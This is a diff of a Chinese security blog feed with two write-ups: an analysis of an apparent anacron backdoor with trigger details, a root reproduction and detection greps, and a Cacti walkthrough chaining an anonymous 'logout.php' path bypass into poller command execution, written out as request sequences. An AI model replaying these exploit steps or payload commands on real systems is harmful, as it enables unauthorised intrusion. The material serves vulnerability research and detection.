-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">setup_hash_index(ind, jr, <span class="string">&quot;&quot;</span>);        <span class="comment">/* jr-&gt;path_to_hash = /tmp/anacron-XXXXXXX */</span></span><br><span class="line">jr-&gt;hash_file_size = DEFAULT_SIZE;    <span class="comment">/* 4096，不是记录里的 75808 */</span></span><br><span class="line"><span class="keyword">if</span> (check_exists(jr) != <span class="number">1</span>) <span class="keyword">goto</span> done; <span class="comment">/* 只 stat().st_size == 4096 */</span></span><br><span class="line"></span><br><span class="line">env_hash_line(jr, data);</span><br></pre></td></tr></table></figure>
-<p><code>data</code>  是个 4096 字节的静态缓冲区，进函数时全是 0。 <code>env_hash_line()</code>  拿它当文本逐行  <code>parse_line()</code> ，空串当然解析失败，于是走到：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="built_in">snprintf</span>(data, <span class="keyword">sizeof</span>(data), err_msgs[err_val], anacrontab, line_num);</span><br></pre></td></tr></table></figure>
-<p>这一步把带 base64 的那条错误提示整个灌进  <code>data</code> ，再逐行重解析；轮到 base64 那一行时  <code>parse_hash_info()</code>  成功，返回记录里的  <code>size</code> ，随后  <code>store_hash()</code>  把 32 字节摘要拷进 job 结构。这里有个很反直觉的点： <code>store_hash()</code>  从来没把记录里的  <code>75808</code>  写回  <code>jr-&gt;hash_file_size</code> ，所以  <code>hash_file_size</code>  自始至终是  <code>DEFAULT_SIZE</code> （4096）， <code>compare_hash()</code>  也只对前 4096 字节做 SHA-256。<strong>记录里的 75808 是摆设，真正的门是「一个 4096 字节文件，SHA-256 等于 d7f2db3b…」。</strong></p>
-<p>顺带一个细节：如果你在 anacrontab 里真写了个坏哈希， <code>complain(err_msgs[2], …)</code>  走的是 150 字节上限的日志缓冲，输出会被截成  <code>AAAAAA (truncated)</code> ；完整的 base64 只会出现在  <code>env_hash_line()</code>  那个 4096 字节的  <code>data</code>  里。</p>
-<p>:::note info 实测环境</p>
-<ul>
-<li>源码：2.3-45 / 2.3-46 / 2.3-52 / 2.3-53 / 2.3-53.1（<span class="exturl" data-url="aHR0cDovL3NuYXBzaG90LmRlYmlhbi5vcmc=">snapshot.debian.org</span> 的 dsc + orig + debian.tar.xz）</li>
-<li>靶场：Debian 13，同机  <code>make -j2</code> ， <code>-d -t &lt;anacrontab&gt; -S /tmp</code>  隔离跑，每轮前清空 /tmp/anacron-*</li>
-<li>本机 Debian 13 的 anacron 候选版本是 2.3-43（系统里没装），不在受影响区间，全程只跑本机隔离目录下的靶场二进制<br />
-:::</li>
-</ul>
-<p>还有一点容易被忽略： <code>check_hash_env()</code>  是在  <code>read_tab()</code>  读完 anacrontab <strong>之前</strong>被  <code>check_default_env()</code>  调起的，走的是  <code>first_env_rec</code>  那条默认环境链。也就是说触发它不需要在  <code>/etc/anacrontab</code>  里加任何一行，一个空 anacrontab 就够了（实测 m=0 时照样命中）。anacron 由 cron.d 的  <code>0anacron</code>  或 systemd timer 以 root 拉起，攻击者只需要能在  <code>/tmp</code>  建文件。</p>
-<h2 id="替换摘要后的隔离复现"><a class="anchor" href="#替换摘要后的隔离复现">#</a> 替换摘要后的隔离复现</h2>
-<p>原像拿不到，能做的就是把记录里的 32 字节摘要换成自制 4KB 测试文件的摘要，重编译后验证整条链。这一步和 Google 的做法一致，区别是记录里的 size 字段保留了 75808，正好验证「size 不会被用到」这个判断：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ python3 mkone.py payload_53.bin p53_anacron</span><br><span class="line">built p53_anacron rec AAAAAAAAEAA0pY+hQ/U5qLzrIr9V5gy15urgLQpgyBv2RzXsDi/UWi91c3Ivc2Jpbi9hbmFjcm9u</span><br></pre></td></tr></table></figure>
-<p><code>payload_53.bin</code>  是 4096 字节： <code>id &gt; /tmp/ana_pwn_53</code>  加 NUL 填充。接下来算触发文件名： <code>print_temp_name()</code>  用  <code>srandom(start_sec)</code>  播种，取 7 位  <code>[a-zA-Z0-9]</code> ，空间虽然有 62⁷ ≈ 3.52×10¹²，但种子是  <code>time(NULL)</code> ，按秒枚举就能算准：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">libc.srandom(t)</span><br><span class="line">name = <span class="string">&quot;/tmp/anacron-&quot;</span> + <span class="string">&#x27;&#x27;</span>.join(chars[libc.random() % <span class="number">62</span>] <span class="keyword">for</span> _ <span class="keyword">in</span> range(<span class="number">7</span>))</span><br></pre></td></tr></table></figure>
-<p>实测确认了名字对得上：调试版打印  <code>ind=/tmp/anacron-5O7DmWs</code> ，正是预建 40 个文件里的一个。40 个文件覆盖  <code>now..now+40</code>  秒，足够兜住  <code>record_start_time()</code>  到  <code>init_temp_file()</code>  之间的那点抖动。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ python3 run_one2.py ./p53_anacron payload_53.bin /tmp/ana_pwn_53</span><br><span class="line">rc=0 dt=0.056 marker=uid=0(root) gid=0(root) groups=0(root) out=Anacron 2.3 started on 2026-12-26 | Normal <span class="built_in">exit</span> (0 <span class="built_in">jobs</span> run)</span><br></pre></td></tr></table></figure>
-<p>命中了，日志却写着「0 jobs run」。先别急着高兴，把锁去掉再跑一次：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ python3 run_one2.py ./p53_anacron payload_53.bin /tmp/ana_pwn_53 none</span><br><span class="line">rc=0 dt=0.002 marker=absent out=Anacron 2.3 started on 2026-12-26 | Normal <span class="built_in">exit</span> (0 <span class="built_in">jobs</span> run)</span><br></pre></td></tr></table></figure>
-<p>同样的二进制、同样的 4KB 文件、同样的摘要，唯一差别是 trigger 不持锁，结果 6 次全没触发，2~3ms 就退出。这就是公开触发脚本里那段「加锁 80ms、解锁 15ms」循环的用处，只是公开分析没解释为什么少不了它。</p>
-<h2 id="隐藏的第三条件opts-1"><a class="anchor" href="#隐藏的第三条件opts-1">#</a> 隐藏的第三条件：opts &gt; 1</h2>
-<p>答案在  <code>runjob.c</code>  的  <code>message_id_header()</code>  第三行：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">int</span> index = jr-&gt;hash_file_size, n = <span class="number">-1</span>, opts = <span class="number">0</span>;</span><br><span class="line"><span class="comment">/* 中间是 context / xinit 那套指针戏法，先略过 */</span></span><br><span class="line">fd = jr-&gt;output_fd = open_file(jr-&gt;path_to_hash, O_RDWR | O_NOFOLLOW, &amp;opts);</span><br><span class="line"><span class="keyword">if</span> (fd == <span class="number">-1</span> || opts &lt;= <span class="number">1</span>)</span><br><span class="line">    <span class="keyword">goto</span> fail;</span><br></pre></td></tr></table></figure>
-<p><code>opts</code>  传进去是  <code>open_locked()</code>  的  <code>locked_by</code> ，而  <code>lock_file()</code>  只在  <code>F_GETLK</code>  报告「别人正锁着」时才写它：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">r = fcntl(fd, F_GETLK, &amp;sfl);</span><br><span class="line"><span class="keyword">if</span> (sfl.l_type == F_UNLCK) <span class="keyword">break</span>;</span><br><span class="line"><span class="keyword">if</span> (p) *p = sfl.l_pid;</span><br><span class="line">usleep(<span class="number">10000</span>); fsync(fd); n--;   <span class="comment">/* 最多重试 10 次 */</span></span><br></pre></td></tr></table></figure>
-<p>于是要通过这个检查，必须同时满足两件事：打开的那一刻文件被另一个进程锁着（ <code>l_pid &gt; 1</code> ），并且在接下来约 100ms 的 10 次重试里锁被放掉，让  <code>lock_file()</code>  能拿到读锁返回 1。 <code>opts</code>  保留着刚才那个 pid， <code>opts &lt;= 1</code>  才为假。少了任何一半都不行：没人持锁时  <code>opts</code>  还是 0，直接 fail；锁一直不放则重试耗尽， <code>open_locked()</code>  返回 -1，同样 fail。</p>
-<p>trigger 的节奏是持锁 60ms、放锁 8ms 循环，把「被锁着」的窗口盖住大部分时间，同时保证 100ms 内必然出现一次空档。12 次实测里 9 次命中，命中耗时 45/45/47/55/56/56/56/76/113ms；3 次失手全是 103~104ms，正好是 10 次重试烧完的时长。换成「不持锁」那 6 次，耗时只有 2~3ms， <code>opts=0</code>  一步就跳走了。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230258077-9gp3v-ana_gate_layout_2hao.png?v=1" alt="闸门与命中后的文件布局" /></p>
-<p>:::warning 要同时满足的两个条件</p>
-<ul>
-<li><code>/tmp/anacron-XXXXXXX</code>  恰好 4096 字节，SHA-256 等于记录里那 32 字节（ <code>d7f2db3b…</code> ）</li>
-<li>打开时被别的进程锁着，且在 10×10ms 重试窗口内放锁， <code>opts</code>  才会保留一个大于 1 的 pid<br />
-:::</li>
-</ul>
-<h2 id="命中之后4096-4303"><a class="anchor" href="#命中之后4096-4303">#</a> 命中之后：4096 → 4303</h2>
-<p>通过  <code>compare_hash()</code>  之后， <code>message_id_header()</code>  往同一个文件里写东西： <code>write_common()</code>  在偏移 4096 处写邮件头，接着写  <code>Message-ID:</code>  加摘要的 base64，再  <code>xwrite(fd, data)</code>  把  <code>data</code> （就是 sha256_hash 读进来的那份 4096 字节）当命令写一遍，然后  <code>xwrite(fd, jr-&gt;command)</code>  又写一遍。实测追加了 207 字节：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">From: Anacron &lt;root&gt;</span><br><span class="line">To: root</span><br><span class="line">Subject: Anacron job &#x27;&#x27; on &lt;host&gt;</span><br><span class="line">Content-Type: text/plain; charset=UTF-8</span><br><span class="line"></span><br><span class="line">Message-ID:NKWPoUP1Oai86yK_VeYMtebq4C0KYMgb9kc17A4v1Fo=id &gt; /tmp/ana_pwn_53id &gt; /tmp/ana_pwn_53</span><br></pre></td></tr></table></figure>
-<p>三处特征都在这里： <code>Subject</code>  里作业名是空串（哨兵 job 的  <code>ident</code>  没赋值）； <code>Message-ID</code>  是 32 字节摘要的 base64（换成原版摘要就是公开 IoC 里那条）；命令写了两遍。随后  <code>run_job()</code>  里  <code>dup2(jr-&gt;output_fd, 1/2)</code>  加  <code>execl(&quot;/bin/sh&quot;, &quot;sh&quot;, &quot;-c&quot;, jr-&gt;command)</code> ， <code>command</code>  指向的就是  <code>data</code> ，root 执行。</p>
-<p>坑也在这里：如果 payload 有 stdout， <code>message_id_header()</code>  结尾的  <code>lseek(fd, 0, SEEK_SET)</code>  会让子进程的输出从偏移 0 开始覆写，文件变成 4325 字节、开头 120 字节是  <code>id</code>  的输出，事后按「前 4096 字节」去复核哈希必然失配。就算 payload 不输出，文件名也已经被撑到 4303 字节，<strong>同名文件只能打一次</strong>：下一轮  <code>check_exists()</code>  看到 4303 ≠ 4096 直接跳过。实测就是这样，第二轮静默返回。</p>
-<h2 id="日志为什么看不见"><a class="anchor" href="#日志为什么看不见">#</a> 日志为什么看不见</h2>
-<p>所有实测里， <code>-d</code>  前台模式一次也没打印过  <code>Job '' hash file /tmp/anacron-… does not exist - skipping</code>  这类 explain 消息，哪怕它本该出现在  <code>check_exists()</code>  里。加调试打印才看到原因：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">DBG before xinit: log_mask=127 njobs=0 ctx=0x...310 N=(nil) H=0x...698 *H=0x...440</span><br><span class="line">DBG after xinit:  log_mask=7   njobs=0 delay=127 N=0x...6e8 *H=0x...440</span><br><span class="line">DBG before xreset: log_mask=7  njobs=0</span><br><span class="line">DBG after xreset:  log_mask=127 njobs=0</span><br></pre></td></tr></table></figure>
-<p><code>check_hash_env()</code>  开头那个  <code>xinit(ctx, init)</code>  就是干这个的： <code>*H</code>  指向的恰好是  <code>log_mask</code> ， <code>xinit</code>  把  <code>INIT_H</code> （ <code>LOG_EMERG|LOG_ALERT|LOG_CRIT</code>  = 7）写进去，explain 级别（NOTICE）整段被掐掉；等  <code>xreset()</code>  收尾时又用读到的旧值 127 写回去。所以「告警静音」只发生在  <code>check_hash_env()</code>  内部那几十行里，恰好覆盖  <code>check_exists()</code>  的提示。</p>
-<p>同一套指针戏法顺手把  <code>njobs</code>  加了一： <code>xreset(ctx, delay, n)</code>  里  <code>*N += n</code> ， <code>N</code>  此时指向  <code>njobs</code> 。所以  <code>njobs</code>  走的是 0 → 1（ <code>check_hash_env</code> ）→ 加上 anacrontab 里的 m 个 → 哨兵启动后  <code>cleanup_mail()</code>  再  <code>xreset(…, -1)</code>  减回去。日志里的任务数永远只等于 m。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230261686-e0yru-ana_mh_matrix_2hao.png?v=1" alt="队列不变式 m×h" /></p>
-<h2 id="队列不变式m-h"><a class="anchor" href="#队列不变式m-h">#</a> 队列不变式：m × h</h2>
-<p>把「anacrontab 里的任务数 m」和「命中条件 h（4096 字节文件 + 摘要匹配 + 锁握手）」摆一起，6 个格子的实测结果如下（ <code>-d -t &lt;tab&gt; -S /tmp</code> ，每格至少两轮）：</p>
-<table>
-<thead>
-<tr>
-<th></th>
-<th>h=0</th>
-<th>h=1</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>m=0</td>
-<td>0 个进程，无 marker</td>
-<td>1 个进程（哨兵），日志「0 jobs run」，marker 命中</td>
-</tr>
-<tr>
-<td>m=1</td>
-<td>1 个进程（realjob），日志「1 job run」</td>
-<td>2 个进程（realjob + 哨兵），日志「1 job run」，marker 命中</td>
-</tr>
-<tr>
-<td>m=2</td>
-<td>2 个进程，日志「2 jobs run」</td>
-<td>3 个进程，日志「2 jobs run」，marker 命中</td>
-</tr>
-</tbody>
-</table>
-<p><code>m=1, h=1</code>  那格最说明问题：日志上规规矩矩写「Normal exit (1 job run)」，进程树里却是  <code>/bin/sh -c id &gt; /tmp/ana_pwn_53</code>  和 realjob 的 echo 同时在跑。公开分析说的「把后门 job 从日志循环里摘出去」（ <code>while (job_array[j] != &amp;sen_job_rec)</code> ）只解释了  <code>fake_jobs()</code> / <code>explain_intentions()</code>  两处循环；计数的加减是另一层，同样是刻意做的。</p>
-<h2 id="各版本对比与-23-531-的遗留文件"><a class="anchor" href="#各版本对比与-23-531-的遗留文件">#</a> 各版本对比与 2.3-53.1 的遗留文件</h2>
-<p>五份源码加三个 deb（2.3-52 / 53 / 53.1 从 snapshot 下载，解包取  <code>/usr/sbin/anacron</code> ）逐项核对：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230253421-l1jfm-ana_version_matrix_2hao.png?v=1" alt="版本矩阵" /></p>
-<ul>
-<li>2.3-46、2.3-52、2.3-53 的 C 代码只差  <code>base64.c</code>  里一个  <code>const</code>  修饰和  <code>global.h</code>  的 hurd 构建修正，同机  <code>make -j2</code>  出来的二进制 sha256 完全一致（ <code>d985f785627ae3ed…</code> ，68,336 字节）。2.3-47 到 2.3-53 基本都是打包改动，后门一直跟着。</li>
-<li>2.3-45 没有  <code>base64.c</code> / <code>sha256.c</code> / <code>check_hash_env</code> ， <code>-H</code>  是非法选项，本地构建 49,064 字节。</li>
-<li>2.3-53.1 确实删掉了  <code>sha256.c</code> 、 <code>check_hash_env</code>  和  <code>-H</code> ，但  <code>base64.c</code>  还躺在  <code>debian/patches/debian-changes</code>  里，被 Makefile 的  <code>$(wildcard *.c)</code>  继续编译链接： <code>nm</code>  能看到  <code>b64_ntop</code> / <code>b64_pton</code>  两个符号，本地构建 53,424 字节（比 2.3-45 多 4,360 字节），发行 deb 里的  <code>/usr/sbin/anacron</code>  39,088 字节， <code>strings</code>  里还带着 base64 字母表。功能上无害，但这不算一次干净的回退，做「回退是否彻底」的核验时值得写进清单。</li>
-<li>2.3-53 的 deb 二进制 51,408 字节， <code>grep -c 'AAAAAAABKCDX' /usr/sbin/anacron</code>  返回 1，这是最快的一行检测。</li>
-</ul>
-<h2 id="内嵌摘要到底是谁的"><a class="anchor" href="#内嵌摘要到底是谁的">#</a> 内嵌摘要到底是谁的</h2>
-<p>记录里的 size 75808 对不上发行包里的  <code>/usr/sbin/anacron</code> ：2.3-53 的 deb 里是 51,408 字节（sha256  <code>a40bc516…</code> ），2.3-53.1 是 39,088 字节（ <code>7bbf7ca4…</code> ）。拿 2.3-53 源码试了 9 组编译参数，想看看能不能复现出 75808 /  <code>d7f2db3b…</code> ：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">-O0                            68336   cebcc6e80883068a</span><br><span class="line">-O2                            62136   763bbf4d64655c53</span><br><span class="line">-Os                            54344   923658baefaf9dc4</span><br><span class="line">-O2 -g1                        89240   daf893a179b4ace0</span><br><span class="line">-O2 -g -fstack-protector    179416   ad83c7605968b461</span><br><span class="line">Debian hardening（无 -g）      61664   0a3266150484</span><br><span class="line">-O3                            62024   ab5e784751ec</span><br><span class="line">-O2 -g -DDEBUG                179000   ac133b38558d</span><br><span class="line">-g -O0                        130584   85cb0789ef4d</span><br></pre></td></tr></table></figure>
-<p>一个都对不上。加上  <code>hash_file()</code>  写记录时会把  <code>realpath()</code>  填进 path 字段，而  <code>/usr/sbin/anacron</code>  是绝对路径，说明记录确实是在某台机器上对某个 75,808 字节的 anacron 跑  <code>-H</code>  得来的，要么是作者自己工具链的构建，要么他先对自制的 4096 字节 payload 算好摘要、再手改 size 和 path 字段伪装成 anacron。哪种情况都说明：<strong>原像只在作者手里</strong>，拿到源码也没法直接触发。</p>
-<p>还有一条走不到的死分支： <code>store_hash()</code>  开头有个  <code>if (strlen(assign) == size)</code> ，成立时走的是「建环境变量」分支，把 path 字符串当变量名、32 字节摘要拼成值塞进  <code>env_rec</code> ，不建 job、也不给  <code>njobs</code>  加一。要触发它得让记录的 size 等于 path 长度（17），硬编码的 75808 永远不会进去，纯属干扰阅读的混淆。</p>
-<h2 id="检测与处置"><a class="anchor" href="#检测与处置">#</a> 检测与处置</h2>
-<p>按实测落几条能直接跑的规则：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1) 二进制里找内嵌记录（2.3-46..53 命中，2.3-53.1 不命中）</span></span><br><span class="line">grep -c <span class="string">&#x27;AAAAAAABKCDX&#x27;</span> /usr/sbin/anacron</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) /tmp 里找命中后的残骸：4096 字节被撑大、带 Message-ID</span></span><br><span class="line">ls -l /tmp/anacron-* 2&gt;/dev/null | awk <span class="string">&#x27;$5 != 4096 &amp;&amp; $5 &gt; 4096&#x27;</span></span><br><span class="line">grep -laF <span class="string">&#x27;Message-ID:&#x27;</span> /tmp/anacron-* 2&gt;/dev/null</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 包版本面（Debian 11/12/13 分别是 2.3-30/36/43，不受影响）</span></span><br><span class="line">dpkg-query -W anacron</span><br></pre></td></tr></table></figure>
-<p>几条排查时需要注意的细节： <code>check_exists()</code>  用的是  <code>stat()</code> （跟随符号链接），但  <code>open()</code>  带  <code>O_NOFOLLOW</code> 。把 40 个候选名全做成指向 4096 字节文件的符号链接， <code>check_exists</code>  放行（返回 1）， <code>open</code>  却直接失败，marker 没出现，所以软链绕过属主走不通。 <code>/tmp</code>  里的残骸会被 payload 的 stdout 覆写头部（ <code>lseek(fd,0)</code>  +  <code>dup2</code> ），只按前 4096 字节算哈希会对不上，取证时要看文件尾部的  <code>Message-ID:</code> 。最后，攻击者自己拥有那个 /tmp 文件，用完就能删，扫不到不等于没中； <code>-d</code>  前台的日志更不可信， <code>m=1,h=1</code>  时它照样只写「1 job run」。</p>
-<p>:::danger 三个检测盲区</p>
-<ul>
-<li><code>/tmp</code>  里那个文件归攻击者所有，用完就能删；扫不到不等于没中</li>
-<li>payload 有 stdout 时会从偏移 0 覆写，按前 4096 字节复核哈希必然失配，要看文件尾部的  <code>Message-ID:</code></li>
-<li><code>-d</code>  前台日志只报 m 个任务，哨兵 job 不计入计数（实测 m=1,h=1 打印「1 job run」，实际 2 个进程）<br />
-:::</li>
-</ul>
-<p>Debian 13 仓库里的 anacron 候选版本是 2.3-43，本来就不在受影响区间；上述测试二进制均只在隔离目录下编译运行。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-159651</tag>
-        <tag>anacron</tag>
-        <tag>供应链后门</tag>
-        <tag>恶意代码分析</tag>
       </tags>
   </entry>
   <entry>
@@ -666,6 +666,85 @@
       </tags>
   </entry>
   <entry>
+    <title>Cacti 的登出豁免不挑页面：免登录能一路走到 poller 命令执行</title>
+    <url>/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/</url>
+    <content><![CDATA[<h2 id="一个尾巴串起整排-console-页面"><a class="anchor" href="#一个尾巴串起整排-console-页面">#</a> 一个尾巴串起整排 Console 页面</h2>
+<p>前一篇里，nginx 的 php location 没有文件存在性检查时， <code>/cacti/user_admin.php/logout.php/</code>  会让  <code>include/auth.php</code>  第 58 行的登出豁免跳过登录检查，四个请求就能建出一个管理员。这篇接着往下做一件事：把 URL 里的  <code>user_admin.php</code>  换成别的页面名。</p>
+<p>结果比预想的远。那个豁免只看  <code>get_current_page()</code>  的返回值，它来自  <code>basename($_SERVER['SCRIPT_NAME'])</code> ，只要 URL 的尾巴是  <code>logout.php</code> （或者  <code>auth_changepassword.php</code> ）， <code>auth.php</code>  就直接  <code>return true</code> ，后面的登录检查、权限检查全部不执行。Console 里每一个 PHP 页面都能这样匿名打开，其中包括 settings.php 的保存接口。</p>
+<p>既然是同一个洞，那就再往下走一步：匿名 POST 改掉  <code>allow_unsafe_metachars</code> ，匿名建一个 Data Input Method 和它的 Data Template、Data Source，等 poller 跑一轮，服务器上的 www-data 就执行了指定的命令。全程没有登录，也没有创建管理员账号。</p>
+<a id="more"></a>
+<h2 id="免登录的不只-user_adminphp"><a class="anchor" href="#免登录的不只-user_adminphp">#</a> 免登录的不只 user_admin.php</h2>
+<p>同一个 requests.Session，一次都没往 index.php 发过登录表单，逐一请求：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /cacti/settings.php/logout.php/?tab=general        → 200  92027  Console &gt; Logout</span><br><span class="line">GET /cacti/data_input.php/logout.php/?action=edit      → 200  20582  Console &gt; Logout</span><br><span class="line">GET /cacti/host.php/logout.php/?action=edit&amp;id=1       → 200  57436  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/logout.php/                  → 200  26482  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/auth_changepassword.php/     → 200  26677  Console &gt; Auth Changepassword</span><br></pre></td></tr></table></figure>
+<p>auth.php 第 58 行那一行写的是两个文件名：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (get_current_page() == <span class="string">&#x27;logout.php&#x27;</span> || get_current_page() == <span class="string">&#x27;auth_changepassword.php&#x27;</span>) &#123;</span><br><span class="line">	<span class="keyword">return</span> <span class="literal">true</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>return true</code>  是 include 的返回值，auth.php 后面关于会话、realm、权限的代码都不再执行。页面本身没有第二道判断，拿到 200 的 settings.php 已经在打印 Site Security 那一栏的复选框了。</p>
+<p>同一套 URL 套在 data_templates.php、data_sources.php、utilities.php 上同样是 200，标题都显示 Console &gt; Logout。把尾巴换成  <code>auth_changepassword.php</code>  结果一样： <code>/cacti/user_admin.php/auth_changepassword.php/</code>  返回 200，标题是 Console &gt; Auth Changepassword，页面里有三条  <code>user_edit</code>  链接。豁免认的是文件名，不是页面本身。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578832161-dna3h-fig1_pathinfo_exempt.png?v=3" alt="匿名访问 settings.php 的一条路径" /></p>
+<h2 id="匿名改设置"><a class="anchor" href="#匿名改设置">#</a> 匿名改设置</h2>
+<p>读得到不等于写得进。settings.php 的  <code>save</code>  分支在  <code>include/auth.php</code>  之后没有别的用户判断，只要 CSRF token 对得上就写库，而 token 就印在同一个匿名 200 响应里。把  <code>tab=general</code>  那一页的表单字段照抄，勾上 Site Security 里的 Allow Unsafe Metacharacters in Data Input Methods：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/cacti/settings.php/logout.php/</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Content-Type</span>: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">__csrf_magic=sid:...&amp;tab=general&amp;action=save&amp;...&amp;allow_unsafe_metachars=on</span><br><span class="line">→ 302  Location: settings.php?tab=general</span><br></pre></td></tr></table></figure>
+<p>之后 settings 表里的值：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select name,value from settings where name=&#x27;allow_unsafe_metachars&#x27;;</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| name                    | value |</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| allow_unsafe_metachars  | on    |</span><br><span class="line">+-------------------------+------+</span><br></pre></td></tr></table></figure>
+<p>这一步没有点任何页面按钮，纯表单字段拼接，返回的 302 和人工点保存时一样。它把  <code>cacti_input_string_is_safe()</code>  的元字符检查短路了。它在  <code>lib/functions.php</code>  第 7416 行，检查到  <code>read_config_option('allow_unsafe_metachars') == 'on'</code>  就放行。拿到这个开关以后，Data Input Method 的 input_string 就可以带引号和管道符。</p>
+<h2 id="建一条-data-input-method让-poller-去跑"><a class="anchor" href="#建一条-data-input-method让-poller-去跑">#</a> 建一条 Data Input Method，让 poller 去跑</h2>
+<p>接下来的三个 POST 都走同样的尾巴，参数就是表单原来的字段：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line">POST /cacti/data_input.php/logout.php/</span><br><span class="line">  name=qa4_anon_di&amp;type_id=1&amp;input_string=/bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br><span class="line">  → 302 data_input.php?header=false&amp;action=edit&amp;id=13</span><br><span class="line"></span><br><span class="line">POST /cacti/data_templates.php/logout.php/?action=template_edit</span><br><span class="line">  template_name=qa4_anon_dt&amp;data_input_id=13&amp;name=qa4_anon&amp;data_source_name=qa4_anon&amp;active=on</span><br><span class="line">  → 302 data_templates.php?header=false&amp;action=template_edit&amp;id=7</span><br><span class="line"></span><br><span class="line">POST /cacti/data_sources.php/logout.php/?action=ds_edit</span><br><span class="line">  data_template_id=7&amp;host_id=1</span><br><span class="line">  → 302 data_sources.php?header=false&amp;action=ds_edit&amp;id=6&amp;host_id=1</span><br></pre></td></tr></table></figure>
+<p>poller_item 自动多出一行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">local_data_id  action  arg1</span><br><span class="line">6              1       /bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br></pre></td></tr></table></figure>
+<p>poller 平时由 cron 跑  <code>poller.php</code> （内部调 cmd.php），等一轮就行；这里直接以 www-data 跑一次：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ runuser -u www-data -- php cmd.php</span><br><span class="line">Total[0.0487] Time: 0.0498 s, Poller: 1, Threads: N/A, Devices: 1, Items: 6, Errors: 1</span><br><span class="line"></span><br><span class="line">$ cat /tmp/cacti4_anon_chain</span><br><span class="line">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure>
+<p>从空会话到 www-data 的命令执行，一共四个 POST，中间没有任何一次登录，也没有创建管理员账号。前篇那四个建管理员的请求，在走这条路的条件下可以整个省掉。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578836408-th3zl-fig2_anon_chain.png?v=3" alt="四个匿名 POST 之后 poller 执行" /></p>
+<h2 id="poller-为什么会执行这条-input_string"><a class="anchor" href="#poller-为什么会执行这条-input_string">#</a> poller 为什么会执行这条 input_string</h2>
+<p>Cacti 的采集模型里，Data Input Method 就是一条要执行的命令加若干占位符。type_id=1 是 Script/Command，poller 从 poller_item 里读出一行 arg1，交给  <code>exec_poll()</code>  执行（ <code>lib/poller.php</code>  第 32 行，用 popen 打开这个字符串），调用点在 cmd.php 第 717 行。所以只要能让 data_input 和 poller_item 落库，就能让 poller 跑任意命令；挡在中间的限制只剩 input_string 的元字符检查，而那个开关匿名就能改。</p>
+<p>换个角度也一样：即便先按前篇建出一个管理员，他在 Console 里能点的也只有同一条 Data Input Method，末尾还是 poller 执行。这条链的终点没变，变的是起点不再需要账号。</p>
+<h2 id="关掉开关也拦不住"><a class="anchor" href="#关掉开关也拦不住">#</a> 关掉开关也拦不住</h2>
+<p>把  <code>allow_unsafe_metachars</code>  关回去再试，带元字符的 input_string 会被拒，页面提示  <code>Input string contains dangerous shell characters</code> ， <code>data_input</code>  里没有新行。</p>
+<p>但  <code>cacti_input_string_is_safe()</code>  只拦元字符。换一条不带任何 shell 元字符的 input_string：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/usr/bin/touch /tmp/cacti4_nometa2</span><br></pre></td></tr></table></figure>
+<p>保存成功（ <code>data_input</code>  id=14），照上面建模板、数据源，poller 跑完， <code>/tmp/cacti4_nometa2</code>  出现，属主 www-data。这个开关管的是「命令行里能不能带管道和引号」，不是「能不能让 poller 跑程序」。要跑复杂的东西，写个脚本传上去再用无元字符的 argv 调它即可。</p>
+<h2 id="五组配置对照"><a class="anchor" href="#五组配置对照">#</a> 五组配置对照</h2>
+<p>固定同一个匿名请求  <code>GET /cacti/user_admin.php/logout.php/</code> ，只改 nginx、php-fpm 或补丁其中一处：</p>
+<ul>
+<li>CentOS Stream 9 的 php.conf 原文（贪婪 split、无文件检查、fix_pathinfo=1）：200，Console &gt; Logout</li>
+<li>location 里加  <code>try_files $fastcgi_script_name =404;</code> ：404</li>
+<li>php-fpm 池里  <code>php_admin_value[cgi.fix_pathinfo] = 0</code> ：404，响应体 25 字节  <code>No input file specified.</code></li>
+<li><code>fastcgi_split_path_info</code>  改成非贪婪  <code>^(.+?\.(?:php|phar))(/.*)$</code> ：200，Login to Cacti</li>
